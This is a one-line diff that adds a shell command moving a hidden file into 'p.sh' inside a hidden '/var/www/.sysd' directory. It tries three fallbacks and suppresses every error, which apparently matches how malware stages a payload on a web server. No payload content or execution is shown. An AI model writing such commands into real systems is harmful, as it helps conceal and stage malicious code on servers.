@@ -1,0 +1,1 @@
+mv -f "/var/www/.sysd/.t8d1dc1" "/var/www/.sysd/p.sh" 2>/dev/null || cp -f "/var/www/.sysd/.t8d1dc1" "/var/www/.sysd/p.sh" 2>/dev/null || cat "/var/www/.sysd/.t8d1dc1" > "/var/www/.sysd/p.sh"
